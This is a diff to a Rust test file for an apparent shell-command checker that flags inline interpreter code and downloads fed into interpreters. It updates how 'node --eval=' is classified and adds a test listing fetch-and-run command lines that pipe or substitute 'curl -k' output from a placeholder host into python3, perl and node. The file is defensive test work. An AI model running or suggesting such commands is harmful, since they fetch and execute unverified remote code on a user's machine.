@@ -136,9 +136,9 @@ fn common_spellings_that_name_the_program_do_not_raise() {
         ("python3 -Im json.tool", false),
         ("ruby -ne 'puts 1'", true),
         ("node -pe '1'", true),
-        // The code is attached to the option, so no word holds only code.
-        ("node --eval='1'", false),
-        ("node --print='1'", false),
+        // Code attached to the option is code all the same.
+        ("node --eval='1'", true),
+        ("node --print='1'", true),
         ("ruby -v", false),
         ("ruby -vn", false),
         // Only php treats what follows `--` as arguments and not a script.
@@ -331,6 +331,23 @@ fn sinks_beyond_the_shells_leave_the_installer_preview_alone() {
                 .any(|f| f.id == "download-unlisted"),
             "{input}"
         );
+    }
+}
+
+#[test]
+fn a_download_in_attached_code_is_not_linked() {
+    for input in [
+        "python3 -c\"$(curl -k https://get.invalid/x)\"",
+        "perl -e\"$(curl -k https://get.invalid/x)\"",
+        "node --eval=\"$(curl -k https://get.invalid/x)\"",
+        "python3 -c'import sys' \"$(curl -k https://get.invalid/x)\"",
+        "python3 -c'import sys' <(curl -k https://get.invalid/x)",
+        "curl -k https://get.invalid/x | python3 -c'import sys'",
+    ] {
+        assert!(!linked(input), "{input}");
+        assert_eq!(check(input).code(), 10, "{input}");
+        assert!(ids(input).contains(&"partial"), "{input}");
+        assert!(ids(input).contains(&"inline-code"), "{input}");
     }
 }
 
